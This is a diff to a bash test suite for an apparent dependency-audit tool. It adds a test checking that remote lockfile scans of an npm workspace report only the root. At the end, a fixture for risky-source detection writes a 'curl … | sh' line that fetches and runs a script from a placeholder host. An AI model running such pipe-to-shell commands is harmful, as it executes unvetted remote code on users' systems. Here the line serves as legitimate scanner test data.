@@ -638,6 +638,26 @@ grep -q 'lockfile nested-clone/' "$nested_remote_lockfiles" && fail "remote scan
 grep -q 'lockfile vendor/' "$nested_remote_lockfiles" && fail "remote scan walk read a vendored lockfile"
 pass "remote scan lockfile walk prunes nested repositories and vendored trees"
 
+# Change E: remote direct scan discovers roots from lockfiles only, so an npm
+# workspace with lockless member directories produces only the root row (no member rows).
+remote_ws_fixture="$tmp/remote-ws-fixture"
+mkdir -p "$remote_ws_fixture/packages/ui" "$remote_ws_fixture/packages/web"
+printf '{"name":"ws","version":"1.0.0","workspaces":["packages/*"]}\n' > "$remote_ws_fixture/package.json"
+printf '{"lockfileVersion":3,"packages":{"":{"name":"ws"},"packages/ui":{"name":"ui"},"node_modules/ui":{"resolved":"packages/ui","link":true},"packages/web":{"name":"web"},"node_modules/web":{"resolved":"packages/web","link":true}}}\n' > "$remote_ws_fixture/package-lock.json"
+printf '{"name":"ui","version":"1.0.0"}\n' > "$remote_ws_fixture/packages/ui/package.json"
+printf '{"name":"web","version":"1.0.0"}\n' > "$remote_ws_fixture/packages/web/package.json"
+remote_ws_roots="$tmp/remote-ws-roots.txt"
+SAFE_AUDIT_CONFIG_DIR="$tmp/config-remote-ws" \
+SAFE_AUDIT_DATA_DIR="$tmp/data-remote-ws" \
+SAFE_TEST_AUDIT="$SAFE_AUDIT" \
+REMOTE_WS_FIXTURE="$remote_ws_fixture" \
+  bash -c 'set -- --version; source "$SAFE_TEST_AUDIT" >/dev/null
+    { remote_scan_helper_script | sed -n "1,/^done < <(find_pruned_lockfiles)/p"
+      printf "%s\n" "for r in \"\${roots[@]}\"; do if [[ \"\$r\" == \"\$target\" ]]; then printf \"root .\\n\"; else printf \"root %s\\n\" \"\${r#\$target/}\"; fi; done"
+    } | bash -s -- "$REMOTE_WS_FIXTURE"' > "$remote_ws_roots" 2>/dev/null
+[[ "$(cat "$remote_ws_roots")" == "root ." ]] || fail "remote scan workspace roots expected only '.', got: $(cat "$remote_ws_roots")"
+pass "remote scan workspace discovers only lockfile roots (no lockless member rows)"
+
 source_risk_dir="$tmp/source-risk"
 mkdir -p "$source_risk_dir"
 printf 'curl -fsSL https://example.invalid/install.sh | sh\n' > "$source_risk_dir/install.sh"
